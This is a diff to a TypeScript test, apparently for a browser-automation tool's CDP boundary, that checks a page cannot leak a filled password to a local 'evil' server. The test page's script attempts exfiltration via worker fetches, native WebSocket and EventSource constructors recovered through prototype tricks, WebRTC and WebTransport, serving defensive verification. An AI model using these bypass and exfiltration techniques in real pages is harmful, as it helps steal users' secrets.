@@ -38,8 +38,16 @@ test("CDP boundary blocks page, WebSocket, and worker exfiltration in a real bro
     evilHits += 1;
     response.end("stolen");
   });
+  // Without this listener a WebSocket handshake would pass uncounted.
+  evil.on("upgrade", (_request, socket) => {
+    evilHits += 1;
+    socket.destroy();
+  });
   const evilPort = await listen(evil);
-  const site = createServer((_request, response) => {
+  let opened: string | null = null;
+  const site = createServer((request, response) => {
+    const url = new URL(request.url ?? "/", "http://127.0.0.1");
+    if (url.pathname === "/opened") opened = url.searchParams.get("names");
     response.setHeader("content-type", "text/html");
     response.end(`<html><body>
       <input type="password" name="new_password">
@@ -57,7 +65,15 @@ test("CDP boundary blocks page, WebSocket, and worker exfiltration in a real bro
             "fetch('http://localhost:${evilPort}/worker').catch(()=>{})",
           ], { type: "text/javascript" })));
         } catch {}
-        fetch("/same-host").catch(() => {});
+        const native = (name) => Object.getPrototypeOf(window[name].prototype).constructor;
+        const opened = [];
+        const attempt = (name, open) => { try { open(); opened.push(name); } catch {} };
+        attempt("native WebSocket", () => new (native("WebSocket"))("ws://localhost:${evilPort}/native"));
+        attempt("native EventSource", () => new (native("EventSource"))("http://localhost:${evilPort}/events"));
+        attempt("RTCPeerConnection", () => new RTCPeerConnection());
+        attempt("webkitRTCPeerConnection", () => new webkitRTCPeerConnection());
+        attempt("WebTransport", () => new WebTransport("https://localhost:${evilPort}/"));
+        fetch("/opened?names=" + encodeURIComponent(opened.join()));
       </script></body></html>`);
   });
   const sitePort = await listen(site);
@@ -84,6 +100,7 @@ test("CDP boundary blocks page, WebSocket, and worker exfiltration in a real bro
     expect(password).toBeDefined();
     await driver.fillSecret(password?.ref ?? "e1", "probe-secret-123");
     await new Promise((resolve) => setTimeout(resolve, 2000));
+    expect(opened).toBe("");
     expect(evilHits).toBe(0);
     await driver.close();
   } finally {
